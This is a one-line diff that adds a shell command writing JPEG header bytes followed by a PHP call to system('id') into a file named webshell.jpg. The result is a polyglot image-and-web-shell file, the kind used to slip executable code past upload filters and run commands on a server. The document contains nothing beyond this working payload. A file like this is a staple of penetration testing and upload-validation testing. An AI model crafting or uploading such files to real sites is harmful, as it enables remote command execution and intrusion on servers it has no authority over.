@@ -1,0 +1,1 @@
+printf "\xff\xd8\xff\xe0<?php system('id'); ?>" > webshell.jpg
